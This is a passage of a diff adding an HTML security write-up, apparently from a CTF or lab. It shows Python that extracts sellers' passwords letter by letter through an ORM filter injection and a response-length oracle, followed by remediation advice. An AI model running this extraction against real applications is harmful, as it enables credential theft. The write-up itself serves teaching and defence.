+        <span class="tok-v">query</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;contains&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;White Mask Varr&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-v">T</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span>
+        <span class="tok-v">r</span> <span class="tok-op">=</span> <span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-v">url</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">=</span><span class="tok-v">json</span><span class="tok-op">.</span><span class="tok-f">dumps</span><span class="tok-op">(</span><span class="tok-v">query</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-v">headers</span><span class="tok-op">=</span><span class="tok-v">header</span><span class="tok-op">,</span> <span class="tok-v">cookies</span><span class="tok-op">=</span><span class="tok-v">cookie</span><span class="tok-op">)</span>
+        <span class="tok-k">if</span> <span class="tok-f">len</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">.</span><span class="tok-v">text</span><span class="tok-op">)</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-n">2</span><span class="tok-op">:</span>   <span class="tok-c"># &quot;[]&quot; has length 2 — anything longer means a match</span>
+            <span class="tok-v">password</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+            <span class="tok-k">break</span>
+
+<span class="tok-c"># marika password</span>
+<span class="tok-v">password2</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-s">&quot;&quot;</span><span class="tok-op">]</span>
+<span class="tok-k">for</span> <span class="tok-v">i</span> <span class="tok-k">in</span> <span class="tok-f">range</span><span class="tok-op">(</span><span class="tok-n">32</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">for</span> <span class="tok-v">letter</span> <span class="tok-k">in</span> <span class="tok-v">letters</span><span class="tok-op">:</span>
+        <span class="tok-v">T</span> <span class="tok-op">=</span> <span class="tok-s">&quot;&quot;</span><span class="tok-op">.</span><span class="tok-f">join</span><span class="tok-op">(</span><span class="tok-v">password2</span><span class="tok-op">)</span> <span class="tok-op">+</span> <span class="tok-f">str</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+        <span class="tok-v">query</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;otherHalf&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;equals&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;Queen Marika&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-v">T</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span>
+        <span class="tok-v">r</span> <span class="tok-op">=</span> <span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-v">url</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">=</span><span class="tok-v">json</span><span class="tok-op">.</span><span class="tok-f">dumps</span><span class="tok-op">(</span><span class="tok-v">query</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-v">headers</span><span class="tok-op">=</span><span class="tok-v">header</span><span class="tok-op">,</span> <span class="tok-v">cookies</span><span class="tok-op">=</span><span class="tok-v">cookie</span><span class="tok-op">)</span>
+        <span class="tok-k">if</span> <span class="tok-f">len</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">.</span><span class="tok-v">text</span><span class="tok-op">)</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-n">2</span><span class="tok-op">:</span>
+            <span class="tok-v">password2</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+            <span class="tok-k">break</span></pre>
+</div>
+
+<div class="through">
+<h2>Remediation</h2>
+<p>Don't let people send their own database filters. Only allow specific, safe things to search by (like item name or category) — never pass whatever JSON the user sends straight into the query.</p>
+<p>Block access to the User table from item searches. There's no good reason a request for "items" should be able to peek at sellers' passwords, even indirectly.</p>
+<p>Watch out for oracle leaking info. Even just knowing "did this match or not" can be enough to guess a password letter by letter. Limit how many filter requests someone can send in a row.</p>
+<p>Don't store plain passwords. Hash them, so even if something like this slips through again, the passwords aren't just sitting there readable.</p>
+</div>
+    </div>
+  </div>
+</div>
+</body>
+</html>
